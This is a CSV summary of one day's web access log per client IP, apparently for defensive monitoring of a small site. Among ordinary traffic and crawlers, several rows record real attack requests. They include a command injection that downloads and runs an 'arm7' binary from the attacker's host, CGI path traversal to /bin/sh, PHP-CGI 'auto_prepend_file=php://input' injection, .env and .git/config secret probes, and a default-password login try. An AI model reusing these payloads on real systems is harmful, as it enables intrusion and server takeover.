@@ -1,0 +1,132 @@
+hits,ip,primeiro_utc,ultimo_utc,status,user_agent_top,paths_amostra
+237,213.209.159.175,22/Sep/2026:01:20:10 +0000,22/Sep/2026:13:12:47 +0000,404:218;200:12;400:4;403:3,"232x Mozilla/5.0 (Windows NT 6.3; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/37.0.2062.120 Safari/537.36",/ | /t4t97dgb5jmf8l | /.env | /../.env | /../../.env
+90,45.138.12.51,22/Sep/2026:03:15:22 +0000,22/Sep/2026:03:16:02 +0000,404:83;200:4;400:2;403:1,87x l9explore/1.2.2,\x16\x03\x01 | / | / | /.env_sample | /v2/.env
+65,179.83.14.3,22/Sep/2026:19:56:59 +0000,22/Sep/2026:21:03:45 +0000,200:57;304:7;408:1,"64x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",/ | /images/brand/luxbrain-logo.jpeg | /api/configuracoes/publicas/redes-sociais | /api/configuracoes/publicas/recaptcha | /assets/login-bg-ByA-x5ZA.jpg
+54,187.32.109.57,22/Sep/2026:18:54:44 +0000,22/Sep/2026:20:57:13 +0000,200:46;401:7;304:1,28x Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:156.0) Gecko/20100101 Firefox/156.0,/ | /assets/index-DJBhRhJB.js | /assets/index-DFlGlvYN.css | /images/brand/luxbrain-logo.jpeg?v=20260820 | /images/brand/luxbrain-logo.jpeg?v=20260820
+48,43.153.206.75,22/Sep/2026:05:55:40 +0000,22/Sep/2026:05:56:08 +0000,404:45;400:2;200:1,48x libredtail-http,/cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/bin/sh | /cgi-bin/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/bin/sh | /hello.world?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input | /?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input | /index.php?%25ADd+allow_url_include%3D1+%25ADd+auto_prepend_file%3Dphp://input
+47,45.170.67.153,22/Sep/2026:19:43:42 +0000,22/Sep/2026:20:03:49 +0000,200:27;304:17;408:2;401:1,"45x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",/ | /assets/index-DJBhRhJB.js | /assets/index-DFlGlvYN.css | /images/brand/luxbrain-logo.jpeg | /assets/login-bg-ByA-x5ZA.jpg
+27,204.76.203.31,22/Sep/2026:00:06:03 +0000,22/Sep/2026:00:06:07 +0000,200:12;404:11;400:4,21x Mozilla/5.0,/ | / | / | / | /
+19,34.146.37.154,22/Sep/2026:14:41:40 +0000,22/Sep/2026:14:41:41 +0000,301:19,19x crusader-worker/1.0,/.env.prod | /.env | /.env.backup | /.env.save | /actuator/configprops
+17,177.103.59.54,22/Sep/2026:19:56:59 +0000,22/Sep/2026:20:18:39 +0000,200:16;408:1,"8x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",/ | /assets/index-DJBhRhJB.js | /assets/index-DFlGlvYN.css | /images/brand/luxbrain-logo.jpeg | /api/configuracoes/publicas/redes-sociais
+13,16.5.0.236,22/Sep/2026:00:21:29 +0000,22/Sep/2026:20:51:52 +0000,200:13,13x Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:71.0) Gecko/20100101 Firefox/71.0,/ | / | / | / | /
+10,45.55.209.236,22/Sep/2026:01:31:36 +0000,22/Sep/2026:01:31:51 +0000,400:4;200:3;404:3,4x -,\x16\x03\x01\x05\xde\x01 | \x16\x03\x01 | \x16\x03\x01 | \x16\x03\x01\x05\xe2\x01 | /
+10,34.53.174.95,22/Sep/2026:06:31:39 +0000,22/Sep/2026:06:36:42 +0000,400:4;408:4;200:2,8x -,/ | \x16\x03\x01\x05\xc4\x01 | / | - | *1
+10,104.199.71.171,22/Sep/2026:07:02:48 +0000,22/Sep/2026:07:07:48 +0000,400:4;408:4;200:2,8x -,\x16\x03\x01\x05\xc4\x01 | / | / | - | -
+7,84.200.91.155,22/Sep/2026:15:09:28 +0000,22/Sep/2026:15:09:30 +0000,404:4;200:2;403:1,"7x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",/.env | /.env.local | /.git/config | /appsettings.json | /config.php
+6,216.73.216.152,22/Sep/2026:00:38:21 +0000,22/Sep/2026:04:37:25 +0000,200:6,"6x Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko; compatible; ClaudeBot/1.0; +claudebot@anthropic.com)",/robots.txt | /sitemap.xml | /robots.txt | /sitemap.xml | /robots.txt
+6,66.132.195.71,22/Sep/2026:05:47:00 +0000,22/Sep/2026:05:51:07 +0000,200:4;404:2,6x Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/),/ | /images/brand/luxbrain-logo.jpeg?v=20260820 | /wiki | /favicon.ico | /_4yinysaaa5obob
+6,207.175.22.11,22/Sep/2026:06:11:38 +0000,22/Sep/2026:06:16:39 +0000,400:4;200:2,4x -,/ | \x16\x03\x01\x05\xc4\x01 | / | *1 | 29\n
+6,189.34.144.226,22/Sep/2026:19:43:51 +0000,22/Sep/2026:19:44:11 +0000,200:4;304:1;408:1,"5x Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",/login | /assets/index-DJBhRhJB.js | /api/configuracoes/publicas/redes-sociais | /api/configuracoes/publicas/recaptcha | /assets/login-bg-ByA-x5ZA.jpg
+6,52.123.190.89,22/Sep/2026:20:52:01 +0000,22/Sep/2026:20:52:05 +0000,200:6,6x Mozilla/5.0 (Windows NT 6.1; WOW64) SkypeUriPreview Preview/0.5 skype-url-preview@microsoft.com,/ | /images/brand/luxbrain-logo.jpeg?v=20260820 | /login | / | /
+5,185.218.86.25,22/Sep/2026:02:25:33 +0000,22/Sep/2026:09:28:52 +0000,200:5,"5x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",/ | / | / | / | /
+5,65.49.1.38,22/Sep/2026:02:44:36 +0000,22/Sep/2026:02:50:57 +0000,400:2;404:2;200:1,"2x Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36",/ | \x16\x03\x01 | \x16\x03\x01 | /images/brand/luxbrain-logo.jpeg?v=20260820 | /geoserver/web/
+5,123.58.210.106,22/Sep/2026:17:08:42 +0000,22/Sep/2026:17:10:41 +0000,400:4;200:1,4x -,\x16\x03\x01 | / | / | \x05\x04 | \x03
+4,91.92.40.236,22/Sep/2026:02:54:49 +0000,22/Sep/2026:09:09:49 +0000,200:4,2x Wget,/ | / | / | /
+4,209.54.106.219,22/Sep/2026:03:58:58 +0000,22/Sep/2026:20:28:19 +0000,404:4,2x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36,/ISAPI/Security/userCheck | /ISAPI/Security/userCheck | /ISAPI/Security/userCheck | /ISAPI/Security/userCheck
+4,176.65.149.199,22/Sep/2026:03:59:10 +0000,22/Sep/2026:05:15:36 +0000,200:4,"1x Mozilla/5.0 (SS; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/129.0.0.0 Safari/537.36",/ | / | / | /
+4,94.183.174.99,22/Sep/2026:04:12:59 +0000,22/Sep/2026:19:38:40 +0000,404:2;200:2,"3x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.85 Safari/537.36 Edg/90.0.818.46",/dispatch.asp | /dispatch.asp | / | /dispatch.asp
+3,195.182.16.23,22/Sep/2026:00:34:14 +0000,22/Sep/2026:17:46:43 +0000,404:3,"3x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.85 Safari/537.36 Edg/90.0.818.46",/SDK/webLanguage | /SDK/webLanguage | /SDK/webLanguage
+3,187.108.1.142,22/Sep/2026:01:21:47 +0000,22/Sep/2026:09:09:49 +0000,301:2;400:1,2x ivre-masscan/1.3 https://github.com/robertdavidgraham/,/ | / | /
+3,85.217.149.22,22/Sep/2026:04:28:32 +0000,22/Sep/2026:04:28:33 +0000,404:2;200:1,"3x Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36 ModatScanner/1.2 (+https://modat.io/)",/ | /images/brand/luxbrain-logo.jpeg?v=20260820 | /favicon.ico
+3,65.49.1.212,22/Sep/2026:05:46:31 +0000,22/Sep/2026:05:57:59 +0000,200:3,"2x Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36",/ | /webui/ | /
+3,66.132.172.108,22/Sep/2026:09:49:50 +0000,22/Sep/2026:09:51:50 +0000,400:2;301:1,2x -,\x16\x03\x01\x01\x0c\x01 | / | *
+3,66.132.172.110,22/Sep/2026:10:31:51 +0000,22/Sep/2026:10:31:51 +0000,400:3,3x -,/ | / | /
+3,87.236.176.209,22/Sep/2026:15:24:40 +0000,22/Sep/2026:15:24:40 +0000,301:3,3x -,/ | / | /nice%20ports%2C/Tri%6Eity.txt%2ebak
+2,45.198.224.188,22/Sep/2026:00:08:28 +0000,22/Sep/2026:17:33:43 +0000,200:1;404:1,1x Mozilla/1.0,/ | /device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=cd%20%2Ftmp%3Brm%20arm7%3B%20wget%20http%3A%2F%2F45.198.224.188%2Farm7%3B%20chmod%20777%20%2A%3B%20.%2Farm7%20tbk
+2,47.253.116.19,22/Sep/2026:01:52:27 +0000,22/Sep/2026:01:52:28 +0000,405:1;200:1,2x Chrome,/dns-query | /dns-query?dns=Jh8BAAABAAAAAAAABmdvb2dsZQNjb20AAAEAAQ
+2,47.245.135.169,22/Sep/2026:04:32:43 +0000,22/Sep/2026:04:32:43 +0000,400:1;200:1,1x -,\x16\x03\x01 | /
+2,103.4.145.10,22/Sep/2026:04:38:23 +0000,22/Sep/2026:11:52:48 +0000,301:2,2x masscan/1.0 (https://github.com/robertdavidgraham/masscan),/ | /
+2,187.17.228.239,22/Sep/2026:08:45:22 +0000,22/Sep/2026:09:10:52 +0000,404:2,2x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36,/admin/config.php | /modules/faxnew/lang
+2,47.89.244.160,22/Sep/2026:09:09:49 +0000,22/Sep/2026:09:09:49 +0000,400:1;200:1,1x -,\x16\x03\x01 | /
+2,34.186.50.80,22/Sep/2026:11:40:48 +0000,22/Sep/2026:11:40:48 +0000,200:2,2x Mozilla/5.0 (compatible; Crusader/1.0),/ | /
+2,222.122.224.114,22/Sep/2026:13:23:11 +0000,22/Sep/2026:13:23:12 +0000,200:1;403:1,"2x Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/81.0.4044.129 Safari/537.36",/ | /.env
+2,216.180.246.175,22/Sep/2026:18:06:46 +0000,22/Sep/2026:18:07:20 +0000,400:2,2x -,/ | /
+1,43.155.162.41,22/Sep/2026:00:00:53 +0000,22/Sep/2026:00:00:53 +0000,200:1,"1x Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",/
+1,40.67.170.13,22/Sep/2026:00:47:47 +0000,22/Sep/2026:00:47:47 +0000,405:1,"1x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/134.2.6187.130 Safari/537.36",/
+1,3.151.194.164,22/Sep/2026:00:59:20 +0000,22/Sep/2026:00:59:20 +0000,200:1,1x visionheight.com/scan Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Chrome/126.0.0.0 Safari/537.36,/
+1,91.196.152.156,22/Sep/2026:01:06:56 +0000,22/Sep/2026:01:06:56 +0000,400:1,1x -,\x16\x03\x03\x02b\x01
+1,91.196.152.226,22/Sep/2026:01:06:59 +0000,22/Sep/2026:01:06:59 +0000,200:1,1x Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:134.0) Gecko/20100101 Firefox/134.0,/
+1,91.196.152.57,22/Sep/2026:01:09:27 +0000,22/Sep/2026:01:09:27 +0000,404:1,1x Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:134.0) Gecko/20100101 Firefox/134.0,/images/brand/luxbrain-logo.jpeg
+1,20.168.10.213,22/Sep/2026:01:09:28 +0000,22/Sep/2026:01:09:28 +0000,200:1,1x Mozilla/5.0 zgrab/0.x,/
+1,20.127.240.127,22/Sep/2026:01:38:43 +0000,22/Sep/2026:01:38:43 +0000,200:1,1x Mozilla/5.0 zgrab/0.x,/actuator/health
+1,172.234.217.192,22/Sep/2026:01:42:55 +0000,22/Sep/2026:01:42:55 +0000,200:1,"1x Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36",/
+1,45.198.224.59,22/Sep/2026:02:18:34 +0000,22/Sep/2026:02:18:34 +0000,404:1,1x -,/api/auth/validate-sso
+1,65.49.1.48,22/Sep/2026:02:49:35 +0000,22/Sep/2026:02:49:35 +0000,404:1,1x Mozilla/5.0 (Windows NT 10.0; rv:108.0) Gecko/20100101 Firefox/108.0,/favicon.ico
+1,20.169.91.29,22/Sep/2026:02:51:07 +0000,22/Sep/2026:02:51:07 +0000,404:1,1x Mozilla/5.0 zgrab/0.x,/developmentserver/metadatauploader
+1,45.79.181.251,22/Sep/2026:02:54:54 +0000,22/Sep/2026:02:54:54 +0000,200:1,"1x Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36",/
+1,51.8.102.111,22/Sep/2026:03:10:30 +0000,22/Sep/2026:03:10:30 +0000,200:1,"1x Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36; compatible; OAI-SearchBot/1.0; +https://openai.com/searchbot",/robots.txt
+1,109.105.210.92,22/Sep/2026:03:11:52 +0000,22/Sep/2026:03:11:52 +0000,200:1,"1x Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.6312.86 Safari/537.36",/
+1,172.239.71.244,22/Sep/2026:03:15:42 +0000,22/Sep/2026:03:15:42 +0000,200:1,"1x Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36",/
+1,43.153.107.22,22/Sep/2026:03:16:55 +0000,22/Sep/2026:03:16:55 +0000,200:1,"1x Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",/
+1,194.195.210.47,22/Sep/2026:03:49:43 +0000,22/Sep/2026:03:49:43 +0000,400:1,1x -,/
+1,172.235.41.245,22/Sep/2026:04:06:55 +0000,22/Sep/2026:04:06:55 +0000,200:1,"1x Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36",/
+1,195.96.139.110,22/Sep/2026:04:08:22 +0000,22/Sep/2026:04:08:22 +0000,200:1,1x Mozilla/5.0 (compatible; InternetMeasurement/1.0; +https://internet-measurement.com/),/
+1,195.96.139.78,22/Sep/2026:04:08:23 +0000,22/Sep/2026:04:08:23 +0000,200:1,1x Mozilla/5.0 (compatible; InternetMeasurement/1.0; +https://internet-measurement.com/),/images/brand/luxbrain-logo.jpeg?v=20260820
+1,172.235.41.203,22/Sep/2026:04:12:56 +0000,22/Sep/2026:04:12:56 +0000,200:1,"1x Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36",/
+1,79.171.112.60,22/Sep/2026:04:22:42 +0000,22/Sep/2026:04:22:42 +0000,301:1,1x masscan/1.0 (https://github.com/robertdavidgraham/masscan),/
+1,195.178.110.204,22/Sep/2026:04:27:04 +0000,22/Sep/2026:04:27:04 +0000,200:1,1x -,/
+1,20.64.98.221,22/Sep/2026:04:33:58 +0000,22/Sep/2026:04:33:58 +0000,200:1,1x Mozilla/5.0 zgrab/0.x,/developmentserver/metadatauploader
+1,45.33.109.8,22/Sep/2026:04:47:08 +0000,22/Sep/2026:04:47:08 +0000,400:1,1x -,\x16\x03\x01
+1,172.232.108.36,22/Sep/2026:05:00:30 +0000,22/Sep/2026:05:00:30 +0000,200:1,1x Mozilla/5.0,/
+1,124.156.179.141,22/Sep/2026:05:02:28 +0000,22/Sep/2026:05:02:28 +0000,200:1,"1x Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",/
+1,172.235.41.44,22/Sep/2026:05:30:42 +0000,22/Sep/2026:05:30:42 +0000,200:1,"1x Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36",/
+1,195.177.94.18,22/Sep/2026:05:44:32 +0000,22/Sep/2026:05:44:32 +0000,403:1,"1x Mozilla/5.0 (Windows NT 5.1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/56.0.2924.87 YaBrowser/17.3.0.1785 Yowser/2.5 Safari/537.36",/.env
+1,100.55.80.54,22/Sep/2026:05:44:56 +0000,22/Sep/2026:05:44:56 +0000,200:1,"1x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36",/
+1,34.227.163.200,22/Sep/2026:05:49:03 +0000,22/Sep/2026:05:49:03 +0000,200:1,"1x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36",/
+1,44.203.253.5,22/Sep/2026:05:49:16 +0000,22/Sep/2026:05:49:16 +0000,200:1,"1x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36",/robots.txt
+1,34.140.3.155,22/Sep/2026:07:07:48 +0000,22/Sep/2026:07:07:48 +0000,200:1,"1x Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",/
+1,212.28.186.169,22/Sep/2026:07:12:48 +0000,22/Sep/2026:07:12:48 +0000,301:1,1x masscan/1.0 (https://github.com/robertdavidgraham/masscan),/
+1,123.132.158.164,22/Sep/2026:07:15:49 +0000,22/Sep/2026:07:15:49 +0000,400:1,1x -,HTTP/1.0
+1,147.185.132.91,22/Sep/2026:07:34:51 +0000,22/Sep/2026:07:34:51 +0000,301:1,"1x Hello from Palo Alto Networks, find out more about our scans in https://docs-cortex.paloaltonetworks.com/r/1/Cortex-Xpanse/Scanning-activity",/
+1,192.248.150.180,22/Sep/2026:07:40:39 +0000,22/Sep/2026:07:40:39 +0000,200:1,1x Mozilla/5.0 (compatible; CyberConvoyScout/1.0; +https://scout.cyberconvoy.co),/
+1,52.4.140.84,22/Sep/2026:07:50:50 +0000,22/Sep/2026:07:50:50 +0000,301:1,"1x Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",/
+1,66.240.236.109,22/Sep/2026:07:52:49 +0000,22/Sep/2026:07:52:49 +0000,200:1,1x Mozilla/5.0 zgrab/0.x,/
+1,43.155.27.244,22/Sep/2026:07:53:03 +0000,22/Sep/2026:07:53:03 +0000,200:1,"1x Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",/
+1,74.7.244.45,22/Sep/2026:09:03:38 +0000,22/Sep/2026:09:03:38 +0000,200:1,"1x Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36; compatible; OAI-SearchBot/1.4; robots.txt; +https://openai.com/searchbot",/robots.txt
+1,74.7.241.6,22/Sep/2026:09:03:38 +0000,22/Sep/2026:09:03:38 +0000,200:1,"1x Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko; compatible; GPTBot/1.4; +https://openai.com/gptbot)",/
+1,40.124.172.29,22/Sep/2026:09:15:52 +0000,22/Sep/2026:09:15:52 +0000,404:1,1x Mozilla/5.0 zgrab/0.x,/hudson
+1,77.239.124.112,22/Sep/2026:09:32:49 +0000,22/Sep/2026:09:32:49 +0000,200:1,1x -,/
+1,146.190.247.209,22/Sep/2026:09:39:50 +0000,22/Sep/2026:09:39:50 +0000,200:1,"1x Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36",/
+1,170.106.167.214,22/Sep/2026:09:47:09 +0000,22/Sep/2026:09:47:09 +0000,200:1,"1x Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",/
+1,165.154.10.165,22/Sep/2026:10:15:08 +0000,22/Sep/2026:10:15:08 +0000,400:1,1x -,/
+1,45.43.60.98,22/Sep/2026:10:44:49 +0000,22/Sep/2026:10:44:49 +0000,400:1,1x libredtail-http,/cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/bin/sh
+1,69.5.169.97,22/Sep/2026:11:01:47 +0000,22/Sep/2026:11:01:47 +0000,200:1,1x Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/),/
+1,69.5.169.38,22/Sep/2026:11:04:49 +0000,22/Sep/2026:11:04:49 +0000,200:1,1x Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/),/
+1,69.5.169.116,22/Sep/2026:11:04:49 +0000,22/Sep/2026:11:04:49 +0000,400:1,1x -,\x16\x03\x01\x02\x9b\x01
+1,69.5.169.106,22/Sep/2026:11:04:49 +0000,22/Sep/2026:11:04:49 +0000,400:1,1x -,\x16\x03\x01\x02\x8c\x01
+1,43.135.172.89,22/Sep/2026:12:09:47 +0000,22/Sep/2026:12:09:47 +0000,200:1,"1x Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",/
+1,204.48.29.28,22/Sep/2026:12:24:47 +0000,22/Sep/2026:12:24:47 +0000,200:1,1x Mozilla/5.0 zgrab/0.x,/
+1,69.5.169.37,22/Sep/2026:12:31:46 +0000,22/Sep/2026:12:31:46 +0000,400:1,1x -,/
+1,8.216.9.246,22/Sep/2026:12:46:48 +0000,22/Sep/2026:12:46:48 +0000,400:1,1x -,/
+1,64.62.156.52,22/Sep/2026:12:48:38 +0000,22/Sep/2026:12:48:38 +0000,400:1,1x -,\x16\x03\x01
+1,43.131.26.226,22/Sep/2026:13:57:42 +0000,22/Sep/2026:13:57:42 +0000,200:1,"1x Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",/
+1,89.248.172.14,22/Sep/2026:15:12:39 +0000,22/Sep/2026:15:12:39 +0000,301:1,"1x Mozilla/5.0 (iPod; U; CPU iPhone OS 3_1_1 like Mac OS X; en-us) AppleWebKit/528.18 (KHTML, like Gecko) Mobile/7C145",/
+1,87.236.176.206,22/Sep/2026:15:24:40 +0000,22/Sep/2026:15:24:40 +0000,200:1,1x Mozilla/5.0 (compatible; InternetMeasurement/1.0; +https://internet-measurement.com/),/
+1,87.236.176.184,22/Sep/2026:15:25:37 +0000,22/Sep/2026:15:25:37 +0000,400:1,1x -,\x03
+1,195.96.139.204,22/Sep/2026:15:25:52 +0000,22/Sep/2026:15:25:52 +0000,400:1,1x -,*
+1,87.236.176.191,22/Sep/2026:15:26:07 +0000,22/Sep/2026:15:26:07 +0000,400:1,1x -,sip:177.67.71.227
+1,185.247.137.183,22/Sep/2026:15:28:43 +0000,22/Sep/2026:15:28:43 +0000,400:1,1x -,*1
+1,195.96.139.187,22/Sep/2026:15:29:40 +0000,22/Sep/2026:15:29:40 +0000,400:1,1x -,7
+1,195.96.139.195,22/Sep/2026:15:31:39 +0000,22/Sep/2026:15:31:39 +0000,400:1,1x -,a
+1,185.247.137.215,22/Sep/2026:15:31:39 +0000,22/Sep/2026:15:31:39 +0000,400:1,1x -,\x13/multistream/1.0.0\n
+1,87.236.176.210,22/Sep/2026:15:32:39 +0000,22/Sep/2026:15:32:39 +0000,400:1,1x -,\x01!\x01\x01\x01\x01\x01\x01\n
+1,185.247.137.211,22/Sep/2026:15:33:43 +0000,22/Sep/2026:15:33:43 +0000,400:1,1x -,CONNECT\n
+1,185.247.137.188,22/Sep/2026:15:33:43 +0000,22/Sep/2026:15:33:43 +0000,400:1,1x -,stats
+1,185.242.226.114,22/Sep/2026:15:34:41 +0000,22/Sep/2026:15:34:41 +0000,400:1,1x -,\x16\x03\x01
+1,87.236.176.215,22/Sep/2026:15:34:41 +0000,22/Sep/2026:15:34:41 +0000,400:1,1x -,@
+1,185.247.137.184,22/Sep/2026:15:36:39 +0000,22/Sep/2026:15:36:39 +0000,400:1,1x -,\x16\x03\x01\x01\n
+1,23.160.24.159,22/Sep/2026:16:03:42 +0000,22/Sep/2026:16:03:42 +0000,405:1,1x -,www.google.com:443
+1,43.153.26.165,22/Sep/2026:16:23:42 +0000,22/Sep/2026:16:23:42 +0000,200:1,"1x Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",/
+1,94.231.206.107,22/Sep/2026:17:01:43 +0000,22/Sep/2026:17:01:43 +0000,400:1,1x -,/
+1,34.57.48.217,22/Sep/2026:17:17:40 +0000,22/Sep/2026:17:17:40 +0000,301:1,1x Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:25.0) Gecko/20100101 Firefox/29.0,/
+1,151.245.151.135,22/Sep/2026:17:49:42 +0000,22/Sep/2026:17:49:42 +0000,200:1,1x Mozilla/5.0 (compatible; ForestEngine/1.0; +https://forestengine.net/),/
+1,204.48.24.63,22/Sep/2026:18:38:40 +0000,22/Sep/2026:18:38:40 +0000,400:1,1x -,/
+1,207.175.120.146,22/Sep/2026:18:46:44 +0000,22/Sep/2026:18:46:44 +0000,200:1,1x python-requests/2.34.2,/
+1,51.8.102.230,22/Sep/2026:19:11:10 +0000,22/Sep/2026:19:11:10 +0000,200:1,"1x Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36; compatible; OAI-SearchBot/1.0; +https://openai.com/searchbot",/robots.txt
+1,43.164.0.21,22/Sep/2026:19:23:41 +0000,22/Sep/2026:19:23:41 +0000,200:1,"1x Mozilla/5.0 (iPhone; CPU iPhone OS 13_2_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/13.0.3 Mobile/15E148 Safari/604.1",/
+1,35.187.94.117,22/Sep/2026:20:01:27 +0000,22/Sep/2026:20:01:27 +0000,200:1,1x python-requests/2.34.2,/
+1,32.194.74.48,22/Sep/2026:20:03:36 +0000,22/Sep/2026:20:03:36 +0000,301:1,1x Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:139.0) Gecko/20100101 Firefox/139.0,/
+1,54.81.151.22,22/Sep/2026:20:03:36 +0000,22/Sep/2026:20:03:36 +0000,200:1,1x Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:139.0) Gecko/20100101 Firefox/139.0,/
+1,185.12.59.118,22/Sep/2026:20:13:06 +0000,22/Sep/2026:20:13:06 +0000,200:1,1x -,/Dr0v
+1,110.38.8.51,22/Sep/2026:20:52:59 +0000,22/Sep/2026:20:52:59 +0000,301:1,1x -,/boaform/admin/formLogin?username=user&psd=user
+1,20.14.94.17,22/Sep/2026:20:57:49 +0000,22/Sep/2026:20:57:49 +0000,400:1,1x -,MGLNDD_177.67.71.227_80\n
